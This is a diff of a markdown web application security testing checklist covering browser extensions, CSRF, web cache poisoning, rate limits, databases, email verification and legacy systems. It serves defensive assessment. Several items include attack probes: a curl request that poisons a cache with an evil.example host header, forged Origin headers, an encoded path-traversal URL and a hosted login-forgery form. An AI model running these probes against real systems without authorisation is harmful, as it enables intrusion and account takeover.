+
+
+## EXT
+
+- [ ] **WEB-EXT-001** Review browser extension permissions, manifest and update path  
+  *Severity if fail:* Medium | *Type:* Config Review, Code Review  
+  *Objective:* Find extensions that ask for too many permissions, run weak policies or load code that nobody reviewed.  
+  *Steps:*
+  1. Read manifest.json and list the permissions, host permissions and content script matches.
+  2. Remove each permission that no feature needs.
+  3. Look for optional permissions where full access is not always needed.
+  4. Look at content_security_policy.extension_pages and make sure scripts load from the package only.
+  5. Search the code for remote scripts and eval-like calls.
+  6. Make sure updates come from the extension store and that the dependencies are audited.
+  *Example:* `unzip ext.crx -d ext; jq .permissions,.host_permissions,.content_security_policy ext/manifest.json; npm audit`  
+  *Expected:* The manifest asks only for needed permissions and a strict policy. The extension loads no remote code, and the dependencies have no known vulnerabilities.  
+  *Refs:* owasp_top10: A02:2025, A03:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-250, CWE-829
+
+- [ ] **WEB-EXT-002** Test extension message handlers for sender validation  
+  *Severity if fail:* High | *Type:* Manual, Code Review  
+  *Objective:* Find extension code that accepts messages from web pages or other extensions and runs privileged actions.  
+  *Steps:*
+  1. List the runtime.onMessage and onMessageExternal handlers, and the externally_connectable settings.
+  2. Send a message from a web page through the content script with a new action name.
+  3. Send a message from another extension or a different frame.
+  4. Check that the handler tests sender.id and sender.origin and allows only known actions and fields.
+  5. Check that the handler does not use message data in innerHTML or eval.
+  *Example:* `DevTools console on a test page: chrome.runtime.sendMessage("<ext-id>",{action:"getToken"}); grep -R "onMessage" ext/`  
+  *Expected:* The handlers check the sender and allow only listed actions with validated fields. A web page cannot start a privileged action or run script.  
+  *Refs:* owasp_top10: A01:2025, A05:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-346, CWE-79
+
+- [ ] **WEB-EXT-003** Test extension storage, data transfer and display of sensitive data  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review  
+  *Objective:* Find extensions that keep secrets in storage, send data in clear text or show data where a web page can read it.  
+  *Steps:*
+  1. Look at chrome.storage and localStorage content after use and look for tokens and personal data.
+  2. Search the code for hard-coded keys.
+  3. Record the network traffic of the extension and make sure it uses HTTPS only.
+  4. Check if the extension adds sensitive data to the DOM of web pages.
+  5. Check if the extension shows data in a popup, options page or side panel instead.
+  6. Check the privacy notice and the opt-out for data collection.
+  *Example:* `DevTools Application tab; mitmproxy with the browser profile; grep -R "apiKey\|secret" ext/`  
+  *Expected:* The extension keeps no secrets in storage or code. All traffic uses HTTPS. Sensitive data shows only in extension UI that page scripts cannot read.  
+  *Refs:* owasp_top10: A04:2025, A02:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-312, CWE-319, CWE-200
 
 
 ## FILE
@@ -2006,1043 +2478,17 @@
   *Expected:* The server rejects every file type outside the documented allowlist, independent of any client-side check.  
   *Refs:* wstg: WSTG-BUSL-08; cheatsheet: File_Upload_Cheat_Sheet; cwe: CWE-434; capec: CAPEC-650
 
-
-## ABUSE
-
-- [ ] **WEB-ABUSE-001** Check that abuse cases exist for each business feature  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds features that nobody reviewed for misuse, so generic security requirements stay unclear.  
-  *Steps:*
-  1. Ask for the list of features and the list of abuse cases.
-  2. Make sure each abuse case has a unique identifier, the affected feature and an attack description.
-  3. Make sure each abuse case is marked technical or business and has a business risk rating.
-  4. Make sure the workshop had business, risk, pentest, technical and QA roles.
-  *Example:* `Spreadsheet with FEATURES, ABUSE CASES and COUNTERMEASURES sheets; CAPEC and OWASP Testing Guide as attack lists`  
-  *Expected:* Each feature has abuse cases with identifier, type and risk rating. The list comes from a documented review.  
-  *Refs:* cheatsheet: Abuse_Case_Cheat_Sheet; capec: CAPEC-17
-
-- [ ] **WEB-ABUSE-002** Check that selected abuse cases become requirements and are validated  
-  *Severity if fail:* Low | *Type:* Config Review, Manual  
-  *Objective:* Finds abuse cases that never reach the specification or whose countermeasures nobody tests.  
-  *Steps:*
-  1. Take five selected abuse cases.
-  2. Make sure each appears as a security requirement or an acceptance criterion in the feature.
-  3. Look in the design notes and code for a reference to the abuse case identifier.
-  4. Make sure an automated test, a SAST rule or a manual check validates each countermeasure.
-  5. Make sure the penetration test scope lists the abuse cases.
-  *Example:* `grep -rn "ABUSE_CASE_" src/ docs/ tests/`  
-  *Expected:* Each selected abuse case has a requirement, a code or design reference and a repeatable validation.  
-  *Refs:* cheatsheet: Abuse_Case_Cheat_Sheet
-
-
-## BOT
-
-- [ ] **WEB-BOT-001** Test rate-limit key design for login and recovery endpoints  
-  *Severity if fail:* High | *Type:* Manual, Automated | *Level:* ASVS L2  
-  *Objective:* Find rate limits that an attacker passes by changing the IP address, the username form or the request timing.  
-  *Steps:*
-  1. Find out which keys the limit uses: IP, session, username or a mix.
-  2. Send many attempts against one username from many source IP addresses.
-  3. Send many usernames from one source IP address.
-  4. Change the username case and add spaces or encoding to reach a new bucket.
-  5. Add X-Forwarded-For and similar headers with new values.
-  6. Send attempts at the end and the start of a time window.
-  7. Make sure the limit answer is a generic 429 without detail.
-  *Example:* `ffuf or Burp Intruder with a rotating X-Forwarded-For; one username with 50 attempts from proxies; compare 429 bodies`  
-  *Expected:* Separate limits apply per username and per source. Header changes and username variants do not reset the counters. Bursts at window edges are blocked.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Bot_Management_and_Anti-Automation_Cheat_Sheet; asvs: V2.4.1; cwe: CWE-307, CWE-799; capec: CAPEC-112
-
-- [ ] **WEB-BOT-002** Test signup, card testing and inventory flows for velocity limits  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find business flows that let bots create fake accounts, test stolen cards or hold stock.  
-  *Steps:*
-  1. List the flows at risk: signup, low-value purchase, cart hold and coupon check.
-  2. Create many accounts with one device and one email domain.
-  3. Try many small payments with different test card numbers.
-  4. Add items to the cart and keep them without payment.
-  5. Look for limits, verification steps and queues in each flow.
-  6. Look at the logs for alerts on these patterns.
-  *Example:* `Burp Turbo Intruder on POST /signup and POST /checkout in a test environment; review the fraud alerts`  
-  *Expected:* Each flow has velocity limits per identity, device and payment data. Cart holds expire. The team gets alerts for the patterns.  
-  *Refs:* owasp_top10: A06:2025; cheatsheet: Bot_Management_and_Anti-Automation_Cheat_Sheet; wstg: WSTG-BUSL-05; asvs: V2.4.1; cwe: CWE-799, CWE-770
-
-
-## CACHE
-
-- [ ] **WEB-CACHE-001** Test unkeyed request inputs for web cache poisoning  
-  *Severity if fail:* High | *Type:* Manual, Automated  
-  *Objective:* Find request inputs that change a cached response but are not part of the cache key.  
-  *Steps:*
-  1. Find cached pages with the response headers Age, X-Cache or CF-Cache-Status.
-  2. Add a cache buster to the URL so that only you see the test entry.
-  3. Send unkeyed inputs one at a time, such as X-Forwarded-Host, X-Forwarded-Scheme and a body on a GET request.
-  4. Look for the value in links, redirects, JSON and response headers.
-  5. Request the same URL without the extra input and look for the changed response.
-  6. Remove the test entry from the cache after the test.
-  *Example:* `curl -s "https://target/?cb=123" -H "X-Forwarded-Host: evil.example"; then curl -s "https://target/?cb=123" | grep evil; Burp Param Miner`  
-  *Expected:* Unkeyed inputs do not change a cacheable response. Forwarded headers are trusted only from the proxy, and the cache key holds every input that changes the output.  
-  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CONF-13; cheatsheet: Web_Cache_Security_Cheat_Sheet; cwe: CWE-444, CWE-524; capec: CAPEC-141
-
-- [ ] **WEB-CACHE-002** Review CDN and proxy cache rules against the origin cache policy  
-  *Severity if fail:* Medium | *Type:* Config Review, Manual | *Level:* ASVS L2  
-  *Objective:* Find CDN or proxy rules that override origin headers and cache sensitive, error or redirect responses.  
-  *Steps:*
-  1. List the cache rules of the CDN and reverse proxy.
-  2. Look for rules that override Cache-Control, or that cache by file extension, path or status code.
-  3. Check the cache policy of error pages, redirects and authentication responses.
-  4. Make sure Vary: Cookie is not the only control for personalized pages.
-  5. Make sure the URL normalization is the same at the CDN, the proxy and the origin.
-  6. Test the purge function for one key or one route group.
-  *Example:* `CDN configuration export; curl -sI of /login, /404, /redirect and /account with and without cookies`  
-  *Expected:* Cache rules follow an allowlist of routes. No rule makes a personalized response public. Purge works for a narrow scope.  
-  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CONF-13; asvs: V14.2.2; cheatsheet: Web_Cache_Security_Cheat_Sheet; cwe: CWE-524; capec: CAPEC-141  
-  *See:* WEB-CONF-013
-
-
-## CODEREV
-
-- [ ] **WEB-CODEREV-001** Check that the secure code review process covers baseline and diff reviews  
-  *Severity if fail:* Medium | *Type:* Config Review, Manual  
-  *Objective:* Finds missing or weak security review of new applications and of code changes.  
-  *Steps:*
-  1. Ask for the secure code review procedure.
-  2. Make sure it defines baseline reviews for new applications, major releases and legacy onboarding.
-  3. Make sure it defines diff-based reviews for pull requests.
-  4. Make sure reviewers get the threat model, earlier findings and a list of high-risk functions before the review.
-  5. Take three recent pull requests. Make sure a security-focused review is on record.
-  *Example:* `Procedure document; gh pr list --state merged --limit 20 --json number,reviews`  
-  *Expected:* A written procedure defines both review types and their inputs. Recent changes have a security-focused review on record.  
-  *Refs:* cheatsheet: Secure_Code_Review_Cheat_Sheet, Threat_Modeling_Cheat_Sheet; cwe: CWE-1059
-
-- [ ] **WEB-CODEREV-002** Review the code for high-risk patterns by scan and by hand  
-  *Severity if fail:* High | *Type:* Code Review  
-  *Objective:* Finds hard-coded secrets, unsafe functions and injectable queries that tools alone may miss.  
-  *Steps:*
-  1. Search the source for hard-coded secrets such as password, api_key and secret assignments.
-  2. Search for unsafe functions such as eval, exec, innerHTML and document.write.
-  3. Search for queries built with string concatenation.
-  4. Read each hit and decide if user-controlled data can reach it.
-  5. Use SAST findings to rank the areas for manual review.
-  *Example:* `grep -riE "password\s*=|api_key\s*=|secret\s*=" src/; grep -rE "eval\(|exec\(|innerHTML|document\.write" src/; grep -rE "SELECT.*\+|executeQuery.*\+" src/`  
-  *Expected:* No hit is exploitable. Each hit has a decision on record. Hard-coded secrets are absent.  
-  *Refs:* cheatsheet: Secure_Code_Review_Cheat_Sheet; cwe: CWE-798, CWE-89, CWE-95, CWE-79
-
-- [ ] **WEB-CODEREV-003** Trace data from sources to sinks across trust boundaries in the code  
-  *Severity if fail:* High | *Type:* Code Review  
-  *Objective:* Finds places where untrusted data reaches a sink without validation, encoding or authorization.  
-  *Steps:*
-  1. List the sources: user input, file uploads, API calls, database reads and environment variables.
-  2. List the sinks: database queries, file writes, output rendering, logs and external APIs.
-  3. Follow each source through validation, transformation and business logic to its sink.
-  4. Make sure each trust boundary has input validation and output encoding.
-  5. Make sure sensitive data has protection that fits its classification at each step.
-  *Example:* `Data flow notes per feature; CodeQL or Semgrep taint rules to find source-sink paths`  
-  *Expected:* Every path from an untrusted source to a sink has validation or encoding at the trust boundary. Sensitive data stays protected.  
-  *Refs:* cheatsheet: Secure_Code_Review_Cheat_Sheet; cwe: CWE-20, CWE-116
-
-
-## CSRF
-
-- [ ] **WEB-CSRF-001** Test origin checks with Origin, Referer and Sec-Fetch-Site headers  
+- [ ] **WEB-FILE-014** Test path traversal with Unicode normalization and overlong UTF-8  
   *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find state-changing endpoints that accept requests from another site because the server does not check the request origin.  
+  *Objective:* Find file handlers that reject ../ on the surface but normalise or decode input to ../ later.  
   *Steps:*
-  1. List the state-changing requests that use cookie authentication.
-  2. Replay each request with an Origin header from an attacker site.
-  3. Replay each request with Origin: null and with the Origin header removed.
-  4. Replay each request with Sec-Fetch-Site: cross-site and a foreign Referer header.
-  5. Look for a safe method such as GET that changes state.
-  6. Make sure the server does not allow the literal null origin or a partial host match.
-  *Example:* `curl -b "session=<id>" -H "Origin: https://evil.example" -H "Sec-Fetch-Site: cross-site" -X POST https://target/account/email -d "email=a@b.test"; also test Origin: https://target.evil.example`  
-  *Expected:* The server rejects cross-site requests that change state. It checks the Origin header, uses Referer only as a fallback, and does not trust null or a partial match.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-SESS-05; asvs: V3.5.1, V3.5.3; cheatsheet: Cross-Site_Request_Forgery_Prevention_Cheat_Sheet; cwe: CWE-352; capec: CAPEC-62; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-- [ ] **WEB-CSRF-002** Test that anti-CSRF tokens are bound to the session and are random  
-  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find CSRF tokens that an attacker can predict, reuse, or use with another account.  
-  *Steps:*
-  1. Collect anti-CSRF tokens from several sessions and users.
-  2. Look at the tokens for patterns, such as a user ID, an email address, or a time value.
-  3. Use a valid token of user A in a request of user B.
-  4. Use a token from before logout or login in a new session.
-  5. Look for tokens in URLs, Referer headers, and logs.
-  6. Send the token in a different place, such as a query parameter, and in an empty form.
-  *Example:* `Burp Sequencer on the token; repeat a POST with the token of another session; compare token values with Burp Comparer`  
-  *Expected:* Each token is unique per session, secret and unpredictable. The server rejects a token of another session, an old token, and an empty token. Tokens are not in URLs.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-SESS-05; asvs: V3.5.1; cheatsheet: Cross-Site_Request_Forgery_Prevention_Cheat_Sheet; cwe: CWE-352; capec: CAPEC-62; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-- [ ] **WEB-CSRF-003** Test double-submit cookie tokens for forgery from a subdomain  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find double-submit CSRF defenses where an attacker can set the token cookie and a matching request value.  
-  *Steps:*
-  1. Find out if the CSRF token is a cookie value that is copied into the request.
-  2. Check if the token is signed (HMAC) and tied to the session.
-  3. Set an own cookie with a chosen token value from a sibling subdomain or over HTTP, in a test environment.
-  4. Send a request with the same chosen value in the cookie and in the header.
-  5. Check if the cookie uses the __Host- prefix and no Domain attribute.
-  *Example:* `Set-Cookie: csrf=attacker; Domain=example.com from a test subdomain, then POST with X-CSRF-Token: attacker`  
-  *Expected:* The server rejects a token that it did not issue for this session. The token cookie cannot be set from another subdomain.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-SESS-05; asvs: V3.3.2; cheatsheet: Cross-Site_Request_Forgery_Prevention_Cheat_Sheet; cwe: CWE-352; capec: CAPEC-62
-
-- [ ] **WEB-CSRF-004** Test login and other pre-session forms for cross-site request forgery  
-  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
-  *Objective:* Find login forms that accept a forged request, which lets an attacker sign the victim in to an attacker account.  
-  *Steps:*
-  1. Open the login form without a session and look for a CSRF token.
-  2. Submit the login request from a page on another origin, in a test environment.
-  3. Check if the victim then works in the attacker account and saves private data there.
-  4. Do the same for the sign-up and password reset forms.
-  *Example:* `Host an HTML form that posts attacker credentials to https://target/login and open it in a browser that has no session`  
-  *Expected:* The login and pre-session forms need a CSRF token or an origin check. A forged login request fails.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-SESS-05; asvs: V3.5.1; cheatsheet: Cross-Site_Request_Forgery_Prevention_Cheat_Sheet; cwe: CWE-352; capec: CAPEC-62
-
-- [ ] **WEB-CSRF-005** Test client-side code for request forgery from URL and DOM inputs  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find client-side CSRF where attacker input in the URL or the DOM makes the page send a state-changing same-origin request.  
-  *Steps:*
-  1. Search the JavaScript for request calls that build the URL or body from location, hash or postMessage data.
-  2. Put path traversal and extra parameters in the input, such as ../ and &action=delete.
-  3. Open a crafted link as the victim and watch the network requests.
-  4. Check if the request carries the CSRF token and the session cookie.
-  *Example:* `https://target/app#/profile/..%2f..%2fadmin%2fdelete ; use browser DevTools network tab and grep the bundle for fetch(`  
-  *Expected:* Client-side code does not build request targets from untrusted input without allowlist checks. The server still checks the token and the origin of each state-changing request.  
-  *Refs:* owasp_top10: A01:2025; wstg: WSTG-SESS-05, WSTG-CLNT-01; cheatsheet: Cross-Site_Request_Forgery_Prevention_Cheat_Sheet; cwe: CWE-352; capec: CAPEC-62
-
-
-## DB
-
-- [ ] **WEB-DB-001** Review database server hardening and default content  
-  *Severity if fail:* Medium | *Type:* Config Review  
-  *Objective:* Find database servers with default accounts, sample data, risky functions or weak host settings.  
-  *Steps:*
-  1. List the database engines and versions and compare them with the vendor security baseline.
-  2. Look for default accounts and sample databases.
-  3. Look for risky features: xp_cmdshell, CLR, the FILE privilege and database links.
-  4. Make sure the service runs as a low-privilege operating system user.
-  5. Make sure the management tools need authentication, HTTPS and network limits.
-  6. Make sure backups are encrypted and have restricted permissions.
-  *Example:* `SQL Server: SELECT name,value_in_use FROM sys.configurations WHERE name IN ('xp_cmdshell','clr enabled'); MySQL: SHOW GRANTS; SELECT user,host FROM mysql.user;`  
-  *Expected:* No default account or sample database remains. Risky features are off. The service has low privilege, and backups and management tools are protected.  
-  *Refs:* owasp_top10: A02:2025; cheatsheet: Database_Security_Cheat_Sheet; cwe: CWE-1188, CWE-250; other: OWASP DevGuide web app checklist: 03-secure-database-access.md
-
-- [ ] **WEB-DB-002** Review application database accounts, permissions and encrypted connections  
-  *Severity if fail:* High | *Type:* Config Review | *Level:* ASVS L2  
-  *Objective:* Find application database accounts with too many rights, shared credentials or unencrypted connections.  
-  *Steps:*
-  1. List the database accounts of each application and environment.
-  2. Make sure each account serves one application and each environment has its own database and account.
-  3. Make sure no account is root, sa or SYS, owns the schema or has administrative rights.
-  4. Compare the granted rights with the needed rights, at table, column or view level.
-  5. Make sure each account connects only from the allowed hosts.
-  6. Make sure the server needs TLS and the client checks the server certificate.
-  7. Make sure the connection string is not in source code.
-  *Example:* `psql: \du+ ; SELECT grantee,table_name,privilege_type FROM information_schema.role_table_grants WHERE grantee='<app>'; SHOW ssl;`  
-  *Expected:* Each application uses its own least-privilege account. Connections use TLS with certificate checks. Credentials are outside the source code.  
-  *Refs:* owasp_top10: A02:2025, A04:2025; cheatsheet: Database_Security_Cheat_Sheet; asvs: V13.2.3; cwe: CWE-250, CWE-319; other: OWASP DevGuide web app checklist: 03-secure-database-access.md
-
-
-## PWD
-
-- [ ] **WEB-PWD-023** Check that a user cannot reuse a recent password  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Find password change and reset flows that accept a password that the user used before.  
-  *Steps:*
-  1. Read the password policy for the rule on password reuse and the number of stored old passwords.
-  2. Change the password to a new value, and then change it back to the old value.
-  3. Use the password reset flow to set the old password again.
-  4. Change the password to a variation of the old value, such as a new digit at the end.
-  5. Make sure the history holds hashes and not plain text.
-  *Example:* `Test account: change Passw0rd-A to Passw0rd-B, then back to Passw0rd-A, in the change form and in the reset form`  
-  *Expected:* The application rejects a recent password in the change flow and in the reset flow, as the policy says. The history holds only hashes.  
-  *Refs:* owasp_top10: A07:2025; wstg: WSTG-ATHN-07; cwe: CWE-262; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-
-## DESER
-
-- [ ] **WEB-DESER-001** Review isolation, logging and monitoring around code that deserializes data  
-  *Severity if fail:* Medium | *Type:* Config Review, Code Review  
-  *Objective:* Find deserialization features that run with high privilege and without logs, which makes abuse hard to limit and to detect.  
-  *Steps:*
-  1. Find the code and services that deserialize data from clients or other systems.
-  2. Check the type allowlist and the integrity check that apply before the object is created.
-  3. Check that the deserializing component runs with low privilege, for example in a temporary container.
-  4. Check the network rules for inbound and outbound connections of that component.
-  5. Send a malformed serialized object and look in the log for the failure.
-  6. Look for an alert on repeated deserialization failures from one client.
-  *Example:* `Search the code for readObject, pickle.loads, unserialize and BinaryFormatter; check container securityContext and egress rules; send a corrupted object`  
-  *Expected:* Deserializing components run with low privilege and limited network access. Failures are logged and repeated failures raise an alert.  
-  *Refs:* owasp_top10: A08:2025; cwe: CWE-502; other: OWASP DevGuide web app checklist: 05-validate-inputs.md  
-  *See:* WEB-INJ-025
-
-
-## ELEV
-
-- [ ] **WEB-ELEV-001** Review code and services that run with elevated privileges  
-  *Severity if fail:* Medium | *Type:* Config Review, Code Review  
-  *Objective:* Find components that hold high privileges longer than needed, which makes any flaw in them more severe.  
-  *Steps:*
-  1. List the services and code paths that run as root, administrator or with raised capabilities.
-  2. Find out why each one needs the privilege and which step uses it.
-  3. Check that the code raises privilege just before that step and drops it as soon as the step ends.
-  4. Check that user input is not processed while the privilege is active.
-  5. Check the process owner and capabilities at run time.
-  *Example:* `ps -eo user,pid,cmd | grep -v "^<app_user>"; getpcaps <pid>; Windows: Get-Process -IncludeUserName; review setuid or impersonation calls in the code`  
-  *Expected:* Elevated privilege is held only for the step that needs it. The application runs as a low-privilege account for all other work.  
-  *Refs:* owasp_top10: A06:2025, A02:2025; cwe: CWE-250, CWE-272; other: OWASP DevGuide web app checklist: 07-access-controls.md
-
-
-## EMAIL
-
-- [ ] **WEB-EMAIL-001** Test email address normalization for duplicate and look-alike accounts  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find identity flows that treat one email address in different ways, which allows duplicate, merged or spoofed accounts.  
-  *Steps:*
-  1. Register an account with a mixed-case domain and then register again with a lowercase domain.
-  2. Register with a different case in the local part and with plus tags and dots.
-  3. Register with a Cyrillic or other look-alike character in the local part and in the domain.
-  4. Use the variants in login, password reset and account linking and look at which account answers.
-  5. Make sure the stored address keeps the original form and the comparison policy is the same in every flow.
-  *Example:* `user@Example.com vs user@example.com; usеr@example.com (Cyrillic e); user+tag@example.com; xn-- punycode domain`  
-  *Expected:* The application applies one documented comparison policy in all flows. Look-alike and equivalent addresses cannot take over or merge with another account.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Email_Validation_and_Verification_Cheat_Sheet; wstg: WSTG-IDNT-04; cwe: CWE-289, CWE-180; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-- [ ] **WEB-EMAIL-002** Test email ownership verification and the email change workflow  
-  *Severity if fail:* High | *Type:* Manual  
-  *Objective:* Find flows that let an attacker use or take over an account with an email address that the attacker does not own.  
-  *Steps:*
-  1. Register and try to use the account before you open the verification link.
-  2. Examine the verification tokens for randomness, single use, and expiry.
-  3. Change the email address and check that the new address needs confirmation before it becomes active.
-  4. Check that the old address gets a notice and that re-authentication is needed.
-  5. Change the address in the request to another user address and look at the result.
-  6. Look in logs for full addresses and for tokens in URLs.
-  *Example:* `Burp Repeater on POST /account/email; compare token values from three registrations; open the same link twice`  
-  *Expected:* The account stays inactive until the address is verified. Tokens are random, single-use and expire. A change needs re-authentication and confirmation, and the old address gets a notice.  
-  *Refs:* owasp_top10: A07:2025; cheatsheet: Email_Validation_and_Verification_Cheat_Sheet; wstg: WSTG-IDNT-02; cwe: CWE-640, CWE-620; other: OWASP DevGuide web app checklist: 06-digital-identity.md
-
-
-## EXT
-
-- [ ] **WEB-EXT-001** Review browser extension permissions, manifest and update path  
-  *Severity if fail:* Medium | *Type:* Config Review, Code Review  
-  *Objective:* Find extensions that ask for too many permissions, run weak policies or load code that nobody reviewed.  
-  *Steps:*
-  1. Read manifest.json and list the permissions, host permissions and content script matches.
-  2. Remove each permission that no feature needs.
-  3. Look for optional permissions where full access is not always needed.
-  4. Look at content_security_policy.extension_pages and make sure scripts load from the package only.
-  5. Search the code for remote scripts and eval-like calls.
-  6. Make sure updates come from the extension store and that the dependencies are audited.
-  *Example:* `unzip ext.crx -d ext; jq .permissions,.host_permissions,.content_security_policy ext/manifest.json; npm audit`  
-  *Expected:* The manifest asks only for needed permissions and a strict policy. The extension loads no remote code, and the dependencies have no known vulnerabilities.  
-  *Refs:* owasp_top10: A02:2025, A03:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-250, CWE-829
-
-- [ ] **WEB-EXT-002** Test extension message handlers for sender validation  
-  *Severity if fail:* High | *Type:* Manual, Code Review  
-  *Objective:* Find extension code that accepts messages from web pages or other extensions and runs privileged actions.  
-  *Steps:*
-  1. List the runtime.onMessage and onMessageExternal handlers, and the externally_connectable settings.
-  2. Send a message from a web page through the content script with a new action name.
-  3. Send a message from another extension or a different frame.
-  4. Check that the handler tests sender.id and sender.origin and allows only known actions and fields.
-  5. Check that the handler does not use message data in innerHTML or eval.
-  *Example:* `DevTools console on a test page: chrome.runtime.sendMessage("<ext-id>",{action:"getToken"}); grep -R "onMessage" ext/`  
-  *Expected:* The handlers check the sender and allow only listed actions with validated fields. A web page cannot start a privileged action or run script.  
-  *Refs:* owasp_top10: A01:2025, A05:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-346, CWE-79
-
-- [ ] **WEB-EXT-003** Test extension storage, data transfer and display of sensitive data  
-  *Severity if fail:* Medium | *Type:* Manual, Config Review  
-  *Objective:* Find extensions that keep secrets in storage, send data in clear text or show data where a web page can read it.  
-  *Steps:*
-  1. Look at chrome.storage and localStorage content after use and look for tokens and personal data.
-  2. Search the code for hard-coded keys.
-  3. Record the network traffic of the extension and make sure it uses HTTPS only.
-  4. Check if the extension adds sensitive data to the DOM of web pages.
-  5. Check if the extension shows data in a popup, options page or side panel instead.
-  6. Check the privacy notice and the opt-out for data collection.
-  *Example:* `DevTools Application tab; mitmproxy with the browser profile; grep -R "apiKey\|secret" ext/`  
-  *Expected:* The extension keeps no secrets in storage or code. All traffic uses HTTPS. Sensitive data shows only in extension UI that page scripts cannot read.  
-  *Refs:* owasp_top10: A04:2025, A02:2025; cheatsheet: Browser_Extension_Vulnerabilities_Cheat_Sheet; cwe: CWE-312, CWE-319, CWE-200
-
-
-## LEGACY
-
-- [ ] **WEB-LEGACY-001** Check the inventory and risk assessment of legacy applications  
-  *Severity if fail:* Medium | *Type:* Manual  
-  *Objective:* Finds unknown or unassessed legacy applications that keep running.  
-  *Steps:*
-  1. Ask for the inventory of legacy applications.
-  2. Make sure each entry has the version, production date, configuration, owner and end-of-life status.
-  3. Make sure each entry has a risk assessment and a threat model.
-  4. Make sure the assessment states the data handled, known vulnerabilities, business impact and pivot risk.
-  *Example:* `Asset inventory export; compare with network scan results`  
-  *Expected:* Every legacy application is in the inventory with version, owner and a current risk assessment.  
-  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104; nist_800_53: CM-8, RA-3
-
-- [ ] **WEB-LEGACY-002** Check access restrictions around a legacy application  
-  *Severity if fail:* High | *Type:* Config Review, Manual  
-  *Objective:* Finds legacy applications that anyone on the network can reach or use with high-risk features.  
-  *Steps:*
-  1. Find the network location of the application. Make sure it sits in a restricted subnet.
-  2. Make sure IP allow-lists or a gateway limit who can connect.
-  3. Scan the hosts. Make sure only needed ports are open.
-  4. Make sure only authenticated users can use it, by the application or by an IdP.
-  5. Make sure high-risk features are off for users who do not need them.
-  *Example:* `nmap -sV -p- HOST; curl -i https://HOST/ without credentials`  
-  *Expected:* Only needed ports are open and only allowed users and networks reach the application. Unused risky features are off.  
-  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-284, CWE-306; nist_800_53: AC-6, SC-7
-
-- [ ] **WEB-LEGACY-003** Check scanning, patching and compensating controls for legacy applications  
-  *Severity if fail:* High | *Type:* Config Review, Manual  
-  *Objective:* Finds legacy applications with known vulnerabilities and no plan to patch or contain them.  
-  *Steps:*
-  1. Make sure a vulnerability scan of the application and its hosts runs on a schedule.
-  2. Take the last scan results. Make sure each finding has a patch or a recorded compensating control.
-  3. Make sure patch priority uses the risk of the application.
-  4. For findings with no patch, make sure the control, an owner and a review date exist.
-  *Example:* `nessus or qualys scan report; patch ticket history`  
-  *Expected:* Scans run regularly. Each finding has a patch or a compensating control with an owner and a review date.  
-  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104; nist_800_53: RA-5, SI-2
-
-- [ ] **WEB-LEGACY-004** Check monitoring and incident response for legacy applications  
-  *Severity if fail:* Medium | *Type:* Config Review, Manual  
-  *Objective:* Finds legacy applications whose attacks go unseen because logs do not reach the security tools.  
-  *Steps:*
-  1. Find how application logs reach the security monitoring system.
-  2. If the format is not supported, look for a converter or a script that reports indicators of compromise.
-  3. Make sure network traffic of the legacy environment is monitored for anomalies.
-  4. Make sure the incident response plan lists the legacy application as a priority system.
-  *Example:* `SIEM search for the legacy host; incident response plan`  
-  *Expected:* Legacy logs or indicator reports reach the monitoring system. The incident response plan names the system as a priority.  
-  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-778; nist_800_53: SI-4, IR-4
-
-- [ ] **WEB-LEGACY-005** Check the maintainability and migration plan of legacy applications  
-  *Severity if fail:* Low | *Type:* Manual  
-  *Objective:* Finds legacy applications that nobody can fix or replace.  
-  *Steps:*
-  1. Ask who can troubleshoot and reconfigure the application. Make sure at least two people can.
-  2. Make sure troubleshooting guides exist for common failures.
-  3. Read the migration plan. Make sure it has steps, an expected completion date and an owner.
-  4. Make sure the plan covers budget, expertise and urgency from the risk profile.
-  *Example:* `Runbooks; migration plan document`  
-  *Expected:* More than one person can maintain the application. A migration plan with steps, date and owner exists.  
-  *Refs:* cheatsheet: Legacy_Application_Management_Cheat_Sheet; cwe: CWE-1104
-
-
-## MFE
-
-- [ ] **WEB-MFE-001** Test micro-frontend iframe sandbox and message sender checks  
-  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
-  *Objective:* Find embedded features that run with the privileges of the host page or accept messages from a wrong sender.  
-  *Steps:*
-  1. List the micro-frontends and how the host loads each one: script, component or iframe.
-  2. Look at the iframe sandbox attribute of each less-trusted feature.
-  3. Make sure allow-scripts and allow-same-origin are not both set for a same-origin frame.
-  4. Send a message from another frame of the same origin and from a sandboxed frame with origin null.
-  5. Make sure the receiver checks event.origin, event.source and the message type and fields.
